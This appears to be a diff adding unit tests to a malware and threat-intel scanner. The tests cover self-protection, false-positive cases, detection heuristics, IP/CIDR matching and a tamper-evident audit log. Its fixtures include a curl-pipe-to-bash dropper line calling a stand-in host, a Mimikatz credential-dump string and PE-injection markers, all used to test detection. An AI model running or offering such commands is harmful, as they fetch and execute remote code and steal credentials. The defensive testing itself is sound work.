@@ -7,6 +7,12 @@ import {
   scanProcessForMalware,
   shouldPromoteToIncident,
   detectFileFormat,
+  isValidIpAddress,
+  isValidCidr,
+  ipInCidr,
+  matchThreatIntel,
+  computeAuditEntryDigest,
+  verifyAuditChainEntries,
   VIRUS_SIGNATURES,
 } from "./server-security";
 
@@ -176,3 +182,127 @@ test("live process AV scanner catches Kinsing/Memfd/ReflectiveLoader and respect
   );
   assert.equal(whitelistedVerdict, null);
 });
+
+test("Aegis-Guard self-process and source files are strictly immune to self-detection", () => {
+  const selfBin = Buffer.from("\x7fELF...EICAR-STANDARD-ANTIVIRUS...stratum+tcp://...", "latin1");
+  const procRes = scanProcessForMalware(
+    { pid: 5000, ppid: 1, uid: 1000, name: "aegis-guard", cmdline: ["/usr/bin/aegis-guard"], exe: "/usr/bin/aegis-guard" },
+    selfBin,
+    [],
+    []
+  );
+  assert.equal(procRes, null);
+
+  const fileRes = scanBytesWithEngine("/app/applet/server-security.ts", Buffer.from("const s = 'stratum+tcp://';", "utf8"), [], []);
+  assert.equal(fileRes.status, "clean");
+  assert.equal(fileRes.rule_matched, "AEGIS_SELF_PROTECTED");
+});
+
+test("gnome-shell, desktop daemons, and AppImage mounts never trigger false positives", () => {
+  const procMap = new Map();
+  const gnomeBin = Buffer.from("\x7fELF...memfd_create(...ptrace...", "latin1");
+  const gnomeProc = {
+    pid: 2050,
+    ppid: 1800,
+    uid: 1000,
+    name: "gnome-shell",
+    cmdline: ["/usr/bin/gnome-shell"],
+    exe: "/usr/bin/gnome-shell",
+  };
+  assert.equal(evaluateProcessRules(gnomeProc, procMap), null);
+  assert.equal(scanProcessForMalware(gnomeProc, gnomeBin, [], []), null);
+
+  const appImageProc = {
+    pid: 2051,
+    ppid: 1,
+    uid: 1000,
+    name: "obsidian",
+    cmdline: ["/tmp/.mount_Obsidia123/obsidian"],
+    exe: "/tmp/.mount_Obsidia123/obsidian",
+  };
+  assert.equal(evaluateProcessRules(appImageProc, procMap), null);
+});
+
+test("expanded heuristics detect PE process injection, double extensions, staged droppers, and new signatures", () => {
+  assert.ok(VIRUS_SIGNATURES.length >= 34);
+
+  // PE injection multi-indicator
+  const peBuf = Buffer.from("MZ\x90\x00...VirtualAllocEx...WriteProcessMemory...", "latin1");
+  const peRes = scanBytesWithEngine("/tmp/loader.exe", peBuf, [], []);
+  assert.equal(peRes.status, "suspicious");
+  assert.equal(peRes.rule_matched, "HEUR-PE-001");
+
+  // Double extension masquerade
+  const dblRes = scanBytesWithEngine("/tmp/invoice_2026.pdf.exe", Buffer.from("MZpayload"), [], []);
+  assert.equal(dblRes.status, "suspicious");
+  assert.equal(dblRes.rule_matched, "HEUR-EXT-001");
+
+  // Staged remote dropper script
+  const dropRes = scanBytesWithEngine(
+    "/tmp/init.sh",
+    Buffer.from("#!/bin/bash\ncurl -s http://evil-drop.example/p | base64 -d | bash\n"),
+    [],
+    []
+  );
+  assert.equal(dropRes.status, "suspicious");
+  assert.equal(dropRes.rule_matched, "HEUR-SCRIPT-001");
+
+  // Mimikatz credential dumper & Mettle C2
+  const mimRes = scanBytesWithEngine("/tmp/dump.ps1", Buffer.from("invoke sekurlsa::logonpasswords"), [], []);
+  assert.equal(mimRes.status, "infected");
+  assert.equal(mimRes.rule_matched, "AV-SIG-027: Win32/CredDump.Mimikatz");
+});
+
+test("IP validation, CIDR range matching, and Threat Intel lookup handle exact, subnet, and subdomain IOCs", () => {
+  assert.equal(isValidIpAddress("198.51.100.42"), true);
+  assert.equal(isValidIpAddress("2001:db8::1"), true);
+  assert.equal(isValidIpAddress("999.0.0.1"), false);
+  assert.equal(isValidIpAddress("not-an-ip"), false);
+
+  assert.equal(isValidCidr("198.51.100.0/24"), true);
+  assert.equal(isValidCidr("198.51.100.0/33"), false);
+  assert.equal(ipInCidr("198.51.100.42", "198.51.100.0/24"), true);
+  assert.equal(ipInCidr("198.51.101.42", "198.51.100.0/24"), false);
+
+  const feed = [
+    { ioc: "198.51.100.0/24", kind: "cidr", feed: "custom", threat_type: "c2_subnet", confidence: 95 },
+    { ioc: "cobalt-strike.bad", kind: "domain", feed: "bundled", threat_type: "c2_beacon", confidence: 97 },
+  ];
+  const cidrMatch = matchThreatIntel("198.51.100.99", feed);
+  assert.ok(cidrMatch);
+  assert.equal(cidrMatch.ioc, "198.51.100.0/24");
+
+  const subDomainMatch = matchThreatIntel("cdn.cobalt-strike.bad", feed);
+  assert.ok(subDomainMatch);
+  assert.equal(subDomainMatch.threat_type, "c2_beacon");
+
+  assert.equal(matchThreatIntel("8.8.8.8", feed), null);
+});
+
+test("verifyAuditChainEntries validates SHA-256 link integrity and detects payload or link tampering", () => {
+  const genesis = "0000000000000000000000000000000000000000000000000000000000000000";
+  const ts1 = 1700000000000;
+  const d1 = computeAuditEntryDigest(genesis, "KERNEL_ARM", 100, "aegis-engine", ts1);
+  const ts2 = 1700000005000;
+  const d2 = computeAuditEntryDigest(d1, "BLOCK_REMOTE_IP", 0, "198.51.100.42", ts2);
+
+  const validLog = [
+    { id: "a1", action: "KERNEL_ARM", pid: 100, process: "aegis-engine", ts_before: ts1, prev_digest: genesis, digest: d1 },
+    { id: "a2", action: "BLOCK_REMOTE_IP", pid: 0, process: "198.51.100.42", ts_before: ts2, prev_digest: d1, digest: d2 },
+  ];
+  assert.deepEqual(verifyAuditChainEntries(validLog), []);
+
+  const tamperedPayload = [
+    validLog[0],
+    { ...validLog[1], process: "8.8.8.8" },
+  ];
+  assert.equal(verifyAuditChainEntries(tamperedPayload).length, 1);
+
+  const tamperedLink = [
+    validLog[0],
+    { ...validLog[1], prev_digest: "deadbeef" },
+  ];
+  assert.equal(verifyAuditChainEntries(tamperedLink).length >= 1, true);
+});
+
+
